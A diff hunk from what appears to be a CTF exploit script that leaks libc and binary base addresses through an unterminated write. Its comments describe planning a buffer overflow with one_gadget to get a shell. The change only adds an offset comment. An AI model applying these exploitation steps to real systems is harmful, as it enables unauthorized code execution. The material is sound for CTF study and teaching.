@@ -47,7 +47,7 @@ def main():
     #This challenge allow us to write but use a risky functions that it not put null bytes at the end of input.
     #It also contain bof.
     #My idea is use this to leak out libc address, then one_gadget through bof and get the shell.
-    libc.address = _leak(8) - 0x231040
+    libc.address = _leak(8) - 0x231040      # 0x239040 on Linux 7.4, see the README
     print(hex(libc.address))
     _base = _leak(32) - 0x5060
     print(hex(_base))
